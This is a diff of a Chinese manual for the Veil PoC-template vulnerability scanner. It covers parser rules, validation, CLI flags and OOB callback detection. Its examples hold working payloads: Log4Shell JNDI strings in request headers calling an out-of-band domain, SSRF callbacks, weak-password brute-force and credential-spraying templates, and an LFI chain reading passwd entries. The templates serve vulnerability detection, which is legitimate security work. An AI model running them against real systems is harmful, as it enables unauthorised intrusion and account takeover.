+> OOB 域名只有在模板被检测到需要 OOB 且 OOB 管理器初始化成功后才会被填充。  
+> 若 OOB 管理器不可用（所有 Provider 均无法连接），`{{oob_domain}}` 会保持原样不被替换。
+
+### 10.6 OOB 轮询参数（内置，不可在 PoC 中修改）
+
+| 参数         | 值      | 说明                              |
+|------------|---------|----------------------------------|
+| 初始等待    | 8 秒    | 等待目标服务器完成异步操作          |
+| 轮询间隔    | 5 秒    | 每次查询之间的等待时间              |
+| 最大轮询次数 | 12 次   | 超过则判定为未收到回调              |
+| 总等待上限  | ~68 秒  | 8 + 12×5 = 68 秒                 |
+
+> 使用 OOB 检测时，建议将请求块的 `#@ timeout:` 设置得足够大（如 `30`），  
+> 避免 HTTP 请求超时后 runner 直接退出而跳过 OOB 轮询。
+
+### 10.7 完整 OOB 示例
+
+#### Log4Shell DNS 回调检测
+
+```poc
+## id: CVE-2021-44228
+## name: Log4Shell JNDI 注入 (CVE-2021-44228)
+## author: hack007x
+## severity: critical
+## cve: CVE-2021-44228
+## tags: log4j,rce,oob,java,jndi
+## description: Apache Log4j2 JNDI 注入，通过 OOB DNS 回调验证漏洞存在
+## affects: Apache Log4j 2.0-beta9 to 2.14.1
+## cvss-score: 10.0
+## verification: true
+
+GET / HTTP/1.1
+Host: {{Hostname}}
+User-Agent: ${jndi:ldap://{{oob_domain}}/ua}
+X-Forwarded-For: ${jndi:ldap://{{oob_domain}}/xff}
+X-Api-Version: ${jndi:ldap://{{oob_domain}}/xav}
+Referer: ${jndi:ldap://{{oob_domain}}/ref}
+
+#@ oob: dns
+#@ timeout: 30
+#@ matcher: oob_received == true
+```
+
+#### SSRF HTTP 回调检测
+
+```poc
+## id: ssrf-detect-001
+## name: SSRF 带外 HTTP 回调检测
+## author: hack007x
+## severity: high
+## tags: ssrf,oob
+
+POST /api/fetch HTTP/1.1
+Host: {{Hostname}}
+Content-Type: application/json
+
+{"url":"{{oob_url}}/ssrf-test"}
+
+#@ oob: http
+#@ timeout: 30
+#@ matcher: oob_received == true
+```
+
+#### 链式请求中使用 OOB（第二步验证）
+
+```poc
+## id: chain-oob-001
+## name: 认证后 SSRF OOB 验证
+## author: hack007x
+## severity: critical
+
+POST /api/login HTTP/1.1
+Host: {{Hostname}}
+Content-Type: application/json
+
+{"username":"admin","password":"admin123"}
+
+#@ matcher: status_code == 200
+#> extract: name=token, from=body, json=$.token, internal=true
+
+---
+
+POST /api/webhook HTTP/1.1
+Host: {{Hostname}}
+Content-Type: application/json
+Authorization: Bearer {{token}}
+
+{"callback":"{{oob_url}}/hook"}
+
+#@ oob: http
+#@ timeout: 30
+#@ matcher: oob_received == true
+```
+
+---
+
+## 11. 注释规则
 
 | 写法               | 效果                         |
 |------------------|------------------------------|
 | `# 任意文字`       | 整行被忽略，不影响任何逻辑    |
 | `#`（单独一行）    | 空注释行，被忽略              |
 
-**注意：以下前缀不是注释，有特殊含义：**
+**以下前缀不是注释，有特殊含义：**
 
 | 前缀   | 含义     |
 |------|--------|
@@ -1007,40 +1612,29 @@ _token={{csrf_token}}&username=admin&password=admin
 | `#@ ` | 指令/匹配器 |
 | `#> ` | 提取器   |
 
-```poc
-# 这是注释，完全忽略
-## name: 测试模板   ← 这是元数据，不是注释
-
-GET /test HTTP/1.1
-# Host 头
-Host: {{Hostname}}
-# 以下是匹配器
-#@ matcher: status_code == 200
-```
+**判定逻辑（源码）：** 一行以 `#` 开头，且第二个字符不是 `#`、`@`、`$`、`>` 时，视为注释。
 
 ---
 
-## 11. 解析器行为与边界规则
-
-这些是解析器的**实际行为**，不了解会造成 POC 写了没有效果，甚至难以排查。
+## 12. 解析器行为与边界规则
 
 ### 前缀必须有空格
 
-| ❌ 错误写法      | 被解析为 | ✅ 正确写法        |
-|---------------|---------|-----------------|
-| `##name: foo` | 静默丢弃 | `## name: foo`  |
-| `#@matcher: x`| 静默丢弃 | `#@ matcher: x` |
-| `#>extract: x`| 静默丢弃 | `#> extract: x` |
-| `#$var = x`   | 静默丢弃 | `#$ var = x`    |
+| ❌ 错误写法        | 被解析为 | ✅ 正确写法        |
+|-----------------|---------|-----------------| 
+| `##name: foo`   | 静默丢弃 | `## name: foo`  |
+| `#@matcher: x`  | 静默丢弃 | `#@ matcher: x` |
+| `#>extract: x`  | 静默丢弃 | `#> extract: x` |
+| `#$var = x`     | 静默丢弃 | `#$ var = x`    |
 
 ### 指令出现位置
 
-| 指令类型     | 必须在请求行**之后**才生效 | 写在请求行之前的结果 |
-|------------|----------------------|------------------|
+| 指令类型     | 必须在请求行之后才生效 | 写在请求行之前的结果 |
+|------------|----------------------|------------------| 
 | `#@ matcher:` 等 | ✅ 是              | **静默丢弃**       |
-| `#> extract:`   | ✅ 是              | **静默丢弃**       |
-| `## `           | 任意位置均生效      | 正常              |
-| `#$ `           | 任意位置均生效      | 正常              |
+| `#> extract:`    | ✅ 是              | **静默丢弃**       |
+| `## `            | 任意位置均生效      | 正常              |
+| `#$ `            | 任意位置均生效      | 正常              |
 
 ### 状态机转换（不可逆）
 
@@ -1053,43 +1647,186 @@ Pre → Headers → Body → Directives
 
 ### 空行的作用
 
-- 在 **Headers 区**遇到空行：触发 Headers → Body 状态转换
-- 在 **Body 区**遇到空行：作为 Body 内容的一部分
-- 在 **Pre 区** 遇到空行：忽略
+| 位置           | 遇到空行时的行为                    |
+|---------------|-----------------------------------|
+| Pre 区        | 忽略                               |
+| Headers 区    | 触发 Headers → Body 状态转换       |
+| Body 区       | 作为 Body 内容的一部分保留         |
+| Directives 区 | 被静默忽略                         |
 
-### `follow_redirects` 的值解析
+### HTTP 客户端行为
 
-只有这三个值为 true：`true`、`1`、`yes`。任何其他值（`false`、`no`、`0`、空等）均为 false。
+- 超时：通过 `context.WithTimeout` 在每次请求时动态创建，读取当前 `client.Timeout` 值
+- 重定向：最多跟随 10 次（`MaxRedirects = 10`）
+- 响应头：多值 Header 只保留第一个值（`resp.Header.Get(k)`）
+- TLS：`-no-verify-ssl` 跳过证书验证（`InsecureSkipVerify: true`）
+- 代理：`-proxy` 指定 HTTP/HTTPS 代理
 
-### `timeout` 的值解析
+### 自动证据收集
 
-必须是能被 `strconv.Atoi` 解析的整数字符串。非整数值（如 `10s`、`abc`）会**静默忽略**，保持默认值 10 秒。
+当匹配器全部通过但没有任何提取器输出时，runner 会自动从 matcher 表达式中收集证据：
 
-### `#$ ` 变量的引号剥离
-
-只剥除**首尾**配对的引号：
-- `"value"` → `value`
-- `'value'` → `value`  
-- `"value with 'single'"` → `value with 'single'`（外层双引号被剥，内部单引号保留）
-- `value without quotes` → `value without quotes`（不加引号也可以）
-
-### 未知的 `#@ ` 指令键
-
-如 `#@ unknown_key: val`，解析器 switch-case 无匹配，**静默丢弃**，不报错。
+- `body contains "literal"` → 在 body 中查找该 literal 并截取周围上下文（最多 60 字符）
+- `body matches /regex/` → 在 body 中执行正则匹配并截取匹配内容（最多 80 字符）
+- `status_code == N` → 显示实际状态码
 
 ---
 
-## 12. 完整综合示例
+## 13. 模板验证（Validator）
 
-### 示例 1：GET 请求 + 多条件匹配
+使用 `-validate` 参数可以在不执行扫描的情况下验证模板的正确性。
+
+```bash
+veil -validate -T templates/
+veil -validate -t specific.poc
+veil -validate                   # 从默认目录 veil_poc/ 验证
+```
+
+### 验证器两遍扫描
+
+**第一遍（原始文本检查）：** 对原始文件逐行扫描，检测所有解析器静默忽略的错误：
+
+- 前缀拼写错误：`##name:`（缺空格）、`#@matcher:`、`#>extract:`、`#$var=`
+- 前缀遗漏：`@ condition: and`（缺 `#`）、`> extract:`（缺 `#`）、`$ var = x`（缺 `#`）
+- `# name: foo` 误用单 `#` 写元数据
+- HTTP 方法大小写错误：`get /path`
+- 指令/提取器出现在请求行之前
+- 未知的元数据键、指令键
+- 无效的 severity、condition、oob、follow_redirects、attack 值
+- 无效的 timeout 值（非整数、负数、超过 300）
+- 提取器缺少 `name=`、缺少方法、正则语法错误
+- 匹配器表达式语法错误
+- Header 行格式错误
+- Directives 区出现的非法行
+
+**第二遍（AST 结构检查）：** 对解析后的数据结构进行验证：
+
+- **必填字段检查**：`id`、`name`、`author`、`severity` 缺失 → ERROR
+- severity 合法性
+- CVE 格式检查（`CVE-YYYY-NNNNN`）
+- CVSS 评分范围（0.0 ~ 10.0）
+- verification 值合法性（`true` / `false`）
+- 变量名合法性
+- HTTP 方法和路径有效性
+- 匹配器表达式完整验证（LHS、运算符、RHS、正则语法、类型兼容性）
+- 提取器完整验证（name、method、pattern）
+- `{{placeholder}}` 占位符可解析性检查（未知变量/函数、参数数量）
+- 跨请求一致性检查（无 matcher 的请求、OOB 配置一致性）
+- 重复提取器名称检测
+
+### 验证结果级别
+
+| 级别      | 含义                                     |
+|---------|----------------------------------------|
+| `ERROR`   | 严重问题，模板无法正常工作                 |
+| `WARNING` | 潜在问题，可能导致意外行为                 |
+| `INFO`    | 信息提示，可能不是问题但值得注意           |
+
+---
+
+## 14. 命令行参数参考
+
+### 目标
+
+| 参数               | 说明                                    |
+|-------------------|---------------------------------------|
+| `-u URL`          | 目标 URL（可重复，逗号分隔多个值）       |
+| `-l FILE`         | 从文件加载目标 URL（每行一个）           |
+
+### 模板
+
+| 参数               | 说明                                    |
+|-------------------|---------------------------------------|
+| `-t PATH`         | .poc 文件、目录或 glob 模式（可重复）    |
+| `-T DIR`          | 目录 — 递归加载所有 *.poc 文件           |
+| _未指定时_         | 默认从 `./veil_poc/` 目录加载           |
+
+### 过滤
+
+| 参数               | 说明                                    |
+|-------------------|---------------------------------------|
+| `-id VALUE`       | 按模板 ID 过滤（可重复，逗号分隔）      |
+| `-severity VALUE` | 按严重级别过滤（可重复，逗号分隔）       |
+| `-tags VALUE`     | 按标签过滤（可重复，逗号分隔）           |
+| `-cve VALUE`      | 按 CVE ID 过滤（可重复，逗号分隔）      |
+
+### HTTP
+
+| 参数                    | 说明                                    |
+|------------------------|---------------------------------------|
+| `-timeout N`           | 请求超时秒数（默认 10）                  |
+| `-proxy URL`           | HTTP/HTTPS 代理地址                     |
+| `-no-verify-ssl`       | 跳过 TLS 证书验证                       |
+| `-no-follow-redirects` | 全局不跟随 HTTP 重定向                   |
+
+### 扫描
+
+| 参数                | 说明                                    |
+|--------------------|---------------------------------------|
+| `-c N`             | 并发 goroutine 数量（默认 10）           |
+
+### 输出
+
+| 参数               | 说明                                    |
+|-------------------|---------------------------------------|
+| `-v`              | 详细输出（显示请求/响应/匹配器过程）      |
+| `-o FILE`         | 将命中结果保存为 JSON 或 HTML 文件       |
+| `-stats`          | 打印严重级别统计信息                     |
+| `-validate`       | 仅验证模板，不执行扫描                   |
+| `-version`        | 打印版本号                              |
+
+### 过滤参数都支持两种写法
+
+```bash
+# 逗号分隔
+veil -u https://target.com -severity critical,high
+
+# 多次重复
+veil -u https://target.com -severity critical -severity high
+
+# 混合使用
+veil -u https://target.com -severity critical,high -severity medium
+```
+
+### JSON 输出格式
+
+```json
+[
+  {
+    "id": "CVE-2021-44228",
+    "template": "Log4Shell JNDI Injection",
+    "path": "veil_poc/cves/2021/CVE-2021-44228.poc",
+    "target": "https://target.com",
+    "severity": "critical",
+    "cve": "CVE-2021-44228",
+    "tags": ["log4j", "rce", "java"],
+    "matched_at": "https://target.com/",
+    "extracted": {
+      "match": "..."
+    }
+  }
+]
+```
+
+---
+
+## 15. 完整综合示例
+
+### 示例 1：完整元数据 + GET 请求
 
 ```poc
+## id: CVE-2022-22965
+
 ## name: Spring Boot Actuator /heapdump 信息泄露
 ## author: veil-team
 ## severity: high
 ## cve: CVE-2022-22965
-## tags: spring, actuator, exposure, java
+## tags: spring,actuator,exposure,java
 ## description: Spring Boot Actuator /heapdump 端点未授权访问，可下载 JVM 堆转储
+## affects: Spring Boot 2.x with actuator enabled
+## reference: https://nvd.nist.gov/vuln/detail/CVE-2022-22965
+## cvss-score: 7.5
+## verification: true
 
 GET /actuator/heapdump HTTP/1.1
 Host: {{Hostname}}
@@ -1102,14 +1839,15 @@ User-Agent: {{random_ua}}
 #@ matcher: header["content-type"] contains "octet-stream"
 ```
 
----
-
 ### 示例 2：POST + JSON Body + 正则提取
 
 ```poc
+## id: user-info-leak-001
+
 ## name: 用户接口未授权访问 - 账号信息泄露
+## author: hack007x
 ## severity: high
-## tags: api, exposure, idor
+## tags: api,exposure,idor
 
 POST /api/v1/user/info HTTP/1.1
 Host: {{Hostname}}
@@ -1120,20 +1858,21 @@ Accept: application/json
 
 #@ condition: and
 #@ matcher: status_code == 200
-#@ matcher: body contains "\"email\""
+#@ matcher: body contains '"email"'
 #@ matcher: body not_contains "error"
 #> extract: name=leaked_email, from=body, regex=/"email"\s*:\s*"([^"]+)"/, group=1
 #> extract: name=user_role, from=body, json=$.data.role
 ```
 
----
-
 ### 示例 3：变量 + 函数组合 + 自定义 Header
 
 ```poc
+## id: tomcat-weak-auth-001
+
 ## name: Tomcat Manager 弱口令检测
+## author: hack007x
 ## severity: medium
-## tags: auth, tomcat, weak-password
+## tags: auth,tomcat,weak-password
 
 #$ username = admin
 #$ password = admin
@@ -1149,16 +1888,20 @@ Accept: text/html
 #@ matcher: body contains "Tomcat Web Application Manager"
 ```
 
----
-
 ### 示例 4：OOB 带外检测（Log4Shell）
 
 ```poc
+## id: CVE-2021-44228
+
 ## name: Log4Shell JNDI 注入 (CVE-2021-44228)
+## author: hack007x
 ## severity: critical
 ## cve: CVE-2021-44228
-## tags: log4j, rce, oob, java, jndi
-## description: Apache Log4j2 <= 2.14.1 JNDI 注入，通过 OOB DNS 回调验证漏洞存在
+## tags: log4j,rce,oob,java,jndi
+## description: Apache Log4j2 <= 2.14.1 JNDI 注入，通过 OOB DNS 回调验证漏洞存在（OOB 由内置 ceye.io 自动处理）
+## affects: Apache Log4j 2.0-beta9 to 2.14.1
+## cvss-score: 10.0
+## verification: true
 
 GET / HTTP/1.1
 Host: {{Hostname}}
@@ -1168,36 +1911,22 @@ X-Api-Version: ${jndi:ldap://{{oob_domain}}/xav}
 Referer: ${jndi:ldap://{{oob_domain}}/ref}
 
 #@ oob: dns
+#@ timeout: 30
 #@ matcher: oob_received == true
 ```
 
----
+> `{{oob_domain}}` 由 OOB 管理器在运行时自动填充，格式为 `<token>.<base_domain>`（如 `abc123.kvdu84.ceye.io`）。  
+> 无需任何命令行参数，启动时工具会自动初始化内置的 ceye.io 配置。
 
-### 示例 5：不跟随重定向 + 响应头匹配
-
-```poc
-## name: 敏感路径未授权重定向检测
-## severity: medium
-## tags: redirect, auth
-
-GET /admin HTTP/1.1
-Host: {{Hostname}}
-
-#@ follow_redirects: false
-#@ timeout: 5
-#@ condition: and
-#@ matcher: status_code == 302
-#@ matcher: header["location"] contains "/login"
-```
-
----
-
-### 示例 6：三步链式请求（注册→登录→利用）
+### 示例 5：三步链式请求
 
 ```poc
+## id: chain-lfi-001
+
 ## name: 注册后任意文件读取
+## author: hack007x
 ## severity: critical
-## tags: register, lfi, chain
+## tags: register,lfi,chain
 
 #$ rand_user = {{random_str(8)}}
 #$ rand_pass = {{md5({{random_str(12)}})}}
@@ -1240,48 +1969,46 @@ Authorization: Bearer {{jwt}}
 #> extract: name=passwd_content, from=body, regex=/(root:[^\n]+)/, group=1
 ```
 
----
-
-### 示例 7：SQL 注入时间盲注（超时检测）
+### 示例 6：不跟随重定向 + 单条复合匹配器
 
 ```poc
-## name: MySQL 时间盲注检测
-## severity: high
-## tags: sqli, blind, mysql, time-based
+## id: redirect-detect-001
 
-GET /api/user?id=1 AND SLEEP(5)-- HTTP/1.1
+## name: 敏感路径未授权重定向检测
+## author: hack007x
+## severity: medium
+## tags: redirect,auth
+
+GET /admin HTTP/1.1
 Host: {{Hostname}}
-User-Agent: {{random_ua}}
 
-#@ timeout: 10
-#@ matcher: status_code == 200
+#@ follow_redirects: false
+#@ timeout: 5
+#@ matcher: status_code == 302 && header["location"] contains "/login"
 ```
 
----
-
-### 示例 8：使用全部提取方法的综合示例
+### 示例 7：使用全部提取方法
 
 ```poc
+## id: extract-demo-001
+
 ## name: 综合信息提取演示
+## author: hack007x
 ## severity: info
-## tags: demo, extract
+## tags: demo,extract
 
 GET /api/debug HTTP/1.1
 Host: {{Hostname}}
 Accept: application/json
 
-# regex 提取：从 body 中提取版本号
+# regex 提取
 #> extract: name=version, from=body, regex=/version["\s:]+([0-9]+\.[0-9]+\.[0-9]+)/, group=1
-
-# json 提取：从 JSON 响应中提取 token
+# json 提取
 #> extract: name=debug_token, from=body, json=$.debug.internal_token
-
-# kval 提取：从响应头中提取 Server 字段
+# kval 提取（从响应头）
 #> extract: name=server_name, from=headers, kval=Server
-
-# kval 提取：从 body 中提取配置
+# kval 提取（从 body）
 #> extract: name=db_version, from=body, kval=mysql_version
-
 # 内部变量
 #> extract: name=session, from=header["set-cookie"], regex=/session=([^;]+)/, group=1, internal=true
 
@@ -1291,9 +2018,81 @@ Accept: application/json
 #@ matcher: status_code == 200
 ```
 
+### 示例 8：多值变量 — 多路径探测（sniper）
+
+```poc
+## id: wp-user-enum-001
+
+## name: WordPress 用户枚举（多路径）
+## author: hack007x
+## severity: medium
+## tags: wordpress,enum
+
+#$ api_path = /wp-json/wp/v2/users?search=@ | /?rest_route=/wp/v2/users&search=@
+
+GET {{api_path}} HTTP/1.1
+Host: {{Hostname}}
+Accept: application/json
+
+#@ matcher: status_code == 200
+#@ matcher: body matches /\[\{"id":\d+/
+#> extract: name=user_info, from=body, regex=/"name"\s*:\s*"([^"]+)"/, group=1
+```
+
+### 示例 9：文件加载 + clusterbomb 弱口令爆破
+
+```poc
+## id: brute-login-001
+
+## name: 后台弱口令爆破
+## author: hack007x
+## severity: high
+## tags: brute,auth,weak-password
+
+#$ username = @file(dicts/usernames.txt)
+#$ password = @file(dicts/passwords.txt)
+
+POST /api/login HTTP/1.1
+Host: {{Hostname}}
+Content-Type: application/json
+
+{"username":"{{username}}","password":"{{password}}"}
+
+#@ attack: clusterbomb
+#@ matcher: status_code == 200
+#@ matcher: body contains '"token"'
+#@ matcher: body not_contains '"error"'
+#> extract: name=login_user, from=body, json=$.data.username
+#> extract: name=login_token, from=body, json=$.data.token
+```
+
+### 示例 10：pitchfork 已知凭据配对验证
+
+```poc
+## id: known-creds-001
+
+## name: 已知凭据验证
+## author: hack007x
+## severity: high
+## tags: auth,creds
+
+#$ user = admin | root | test | operator
+#$ pass = admin123 | toor | test123 | oper@tor
+
+POST /login HTTP/1.1
+Host: {{Hostname}}
+Content-Type: application/x-www-form-urlencoded
+
+username={{user}}&password={{pass}}
+
+#@ attack: pitchfork
+#@ matcher: status_code == 302
+#@ matcher: header["location"] contains "/dashboard"
+```
+
 ---
 
-## 13. 常见错误与正确写法对照表
+## 16. 常见错误与正确写法对照表
 
 | 错误写法 | 错误原因 | 正确写法 |
 |--------|--------|--------|
@@ -1302,20 +2101,28 @@ Accept: application/json
 | `#>extract: name=x` | `#>` 后面没有空格，静默丢弃 | `#> extract: name=x, regex=/pattern/` |
 | `#$var = hello` | `#$` 后面没有空格，静默丢弃 | `#$ var = hello` |
 | `@ condition: and` | 缺少开头的 `#`，静默丢弃 | `#@ condition: and` |
-| `## severity: High` | 值建议小写（解析器会 `ToLower`，但规范写法是小写） | `## severity: high` |
-| `#@ condition: AND` | 解析器执行 `strings.ToLower`，`AND` 会被转为 `and`，可以用，但建议小写 | `#@ condition: and` |
-| `#@ timeout: 10s` | 值必须是纯整数，`10s` 无法被 `Atoi` 解析，静默保持默认值 10 | `#@ timeout: 10` |
-| `#@ follow_redirects: no` | `no` 不在 `true/1/yes` 中，被解析为 `false` | `#@ follow_redirects: false` |
-| `#@ oob: http-callback` | 不在 `dns/http` 中，静默赋值为 `http-callback`（不生效） | `#@ oob: http` |
-| `#@ matcher: ` | 值为空，matcher 为空字符串，EvaluateAll 返回 true（误报） | 写完整表达式 |
+| 缺少 `## id:` | 必填字段缺失，模板被 SKIP | 必须写 `## id: xxx` |
+| 缺少 `## name:` | 必填字段缺失，模板被 SKIP | 必须写 `## name: xxx` |
+| 缺少 `## author:` | 必填字段缺失，模板被 SKIP | 必须写 `## author: xxx` |
+| 缺少 `## severity:` | 必填字段缺失，模板被 SKIP | 必须写 `## severity: xxx` |
+| `## severity: High` | 可工作（自动 ToLower），但推荐小写 | `## severity: high` |
+| `## cvss-score: 15` | 超出 0-10 范围，验证报 ERROR | `## cvss-score: 7.5` |
+| `## verification: yes` | 只接受 true/false | `## verification: true` |
+| `#@ timeout: 10s` | 值必须是纯整数，静默保持默认 10 | `#@ timeout: 10` |
+| `#@ follow_redirects: no` | `no` 不在 true/1/yes 中，解析为 false | `#@ follow_redirects: false` |
+| `#@ oob: http-callback` | 不在 dns/http 中 | `#@ oob: http` |
+| `#@ attack: bruteforce` | 不在 sniper/pitchfork/clusterbomb 中 | `#@ attack: clusterbomb` |
+| `#@ matcher: ` | 值为空，空 matcher 会被当作 true | 写完整表达式 |
 | `#@ matcher: body contains error` | 字符串右值没加引号 | `#@ matcher: body contains "error"` |
-| `#@ matcher: status_code contains "200"` | `status_code` 是整数，不能用 `contains` | `#@ matcher: status_code == 200` |
-| `#> extract: regex=/pattern/` | 缺少 `name=`，提取器被整体丢弃 | `#> extract: name=x, regex=/pattern/` |
-| `#@ matcher: body == error` | `==` 字符串比较右值应加引号 | `#@ matcher: body == "error"` |
-| `#@ matcher: status_code == "200"` | 状态码是整数，不需要引号（但实际上引号会被解析后做字符串比较，因为 `"200"` 无法被 `Atoi` 解析，会退化为字符串比较） | `#@ matcher: status_code == 200` |
-| 在第一个请求行**之前**写 `#@ matcher:` | 静默丢弃 | 把 matcher 写在请求行之后 |
-| 在 Directives 区写普通文本行 | 静默丢弃 | 删除或改为注释 |
+| `#@ matcher: status_code contains "200"` | status_code 是整数，不能用 contains | `#@ matcher: status_code == 200` |
+| `#> extract: regex=/pattern/` | 缺少 `name=`，提取器被丢弃 | `#> extract: name=x, regex=/pattern/` |
+| `get /path HTTP/1.1` | HTTP 方法必须大写 | `GET /path HTTP/1.1` |
+| 请求行之前写 `#@ matcher:` | 静默丢弃 | 把 matcher 写在请求行之后 |
+| 在 Directives 区写普通文本 | 静默丢弃 | 删除或改为注释 |
+| `body contains "[{\"id"` | `\"` 不会被反转义为 `"`，实际比较含反斜杠的字面值，导致匹配失败 | 用 `matches` 正则：`body matches /\[\{"id/`，或用单引号：`body contains '{"id'` |
+| `#$ path = @file(dict.txt)` 文件不存在 | 变量为空，请求中 `{{path}}` 不会被替换 | 确保文件路径正确，相对路径基于 PoC 文件所在目录 |
+| `#$ var = a \| b` | `\|` 不是转义，会被当作三个值 `a \`、空、`b` | 如果值本身包含 `|` 字符，用引号包裹整个值 |
 
 ---
 
-*Veil v1.0 · POC 编写完全手册 · 如有问题请提交 Issue*
+*Veil v1.1.0 · PoC 编写完全手册 · 如有问题请提交 Issue*
